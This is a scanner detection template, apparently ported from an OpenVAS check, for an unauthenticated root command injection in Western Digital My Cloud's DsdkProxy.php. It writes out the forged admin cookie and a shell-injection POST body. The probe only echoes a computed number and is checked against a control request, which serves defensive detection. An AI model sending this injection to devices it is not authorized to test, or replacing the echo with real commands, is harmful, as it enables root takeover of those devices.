@@ -1,0 +1,91 @@
+# Western Digital My Cloud — command injection in /web/dsdk/DsdkProxy.php (no CVE)
+#
+# DsdkProxy.php trusts a forged admin cookie and passes the POST body to a shell, so a body such as
+# "';echo `id`;'" runs a command as root. The cookie value that reaches the command line is
+# 'isAdmin=1;username=admin" -s 1337 -c "'.
+#
+# Detection (QoD 97, category rce): POST /web/dsdk/DsdkProxy.php with that cookie and the body
+# "';echo $((A*B));'" for two random numbers; the reply must contain the product A*B, which only
+# a shell that evaluates the arithmetic prints (the request carries the expression, never the product).
+# Control: the same request with a body that has no injection must not return the product.
+# Only an echo of a number is run; nothing is written or changed.
+#
+# Ported from OpenVAS/Greenbone NVT 2017/gb_wd_mycloud_rce2.nasl (GPL-2.0-only).
+# Improvement: computed-marker proof instead of id, and a no-injection control request.
+uid: c08b0903-8ba3-463c-9c23-f700270381b8
+name: "Western Digital My Cloud DsdkProxy.php command injection"
+description: |
+  The /web/dsdk/DsdkProxy.php script of Western Digital My Cloud devices accepts a forged administrator
+  cookie and passes the request body to a shell, so an unauthenticated attacker can run commands as root.
+
+  The test posts a body that makes the shell print the product of two random numbers and reports the device when
+  the reply contains that product, which only command execution can produce. A request with a harmless body is sent
+  as a control. Only a number is printed; nothing is written or changed on the target.
+cves: []
+severity: critical
+category: rce
+confidence_base: 0.25
+tags: [western-digital, wd, my-cloud, command-injection, rce]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+
+steps:
+  - id: gen
+    action: script
+    code: |
+      let a = rand_int(1000, 9000);
+      let b = rand_int(1000, 9000);
+      let body = "';echo $((" + a.to_string() + "*" + b.to_string() + "));'";
+      let cbody = "noctis" + rand_hex(4);
+      let cookie = "isAdmin=1;username=admin\" -s 1337 -c \"";
+      let th = target_host;
+      let pre = "POST /web/dsdk/DsdkProxy.php HTTP/1.0\r\nHost: " + th + "\r\nCookie: " + cookie + "\r\nContent-Type: application/x-www-form-urlencoded\r\nContent-Length: ";
+      #{ prod: (a * b).to_string(),
+         probe: pre + body.len().to_string() + "\r\n\r\n" + body,
+         ctl: pre + cbody.len().to_string() + "\r\n\r\n" + cbody }
+    store_as: g
+
+  - id: init-c
+    action: set_var
+    var_name: c
+    var_value: {connected: false, banner: ""}
+
+  - id: probe
+    action: tcp_connect
+    port: "{{port}}"
+    send: "{{g.probe}}"
+    timeout_secs: 10
+    store_as: p
+
+  - id: control
+    action: tcp_connect
+    port: "{{port}}"
+    send: "{{g.ctl}}"
+    condition: "p.connected == true && type_of(p.banner) == \"string\" && p.banner.contains(g.prod)"
+    timeout_secs: 10
+    store_as: c
+
+  - id: verdict
+    action: script
+    code: |
+      let pb = if type_of(p.banner) == "string" { p.banner } else { "" };
+      let cb = if type_of(c.banner) == "string" { c.banner } else { "" };
+      let re = "(^|[^0-9])" + g.prod + "([^0-9]|$)";
+      #{ hit: pb.starts_with("HTTP/1.") && egrep(re, pb) != "" && c.connected == true && egrep(re, cb) == "" }
+    store_as: res
+
+  - id: report
+    action: match
+    source: res.hit
+    pattern: "^true$"
+    condition: "res.hit"
+    on_match:
+      finding:
+        title: "Western Digital My Cloud DsdkProxy.php command injection"
+        description: "POST /web/dsdk/DsdkProxy.php with a forged admin cookie returned the product of two random numbers computed by a shell expression in the request body, while a request with a harmless body did not."
+        remediation: "Update the My Cloud firmware to the latest release and do not expose the device web interface to untrusted networks."
+        confidence_delta: 0.70
+        qod: 97
+        evidence: "The shell expression in the POST body was evaluated and its result {{g.prod}} returned"
+      stop: true
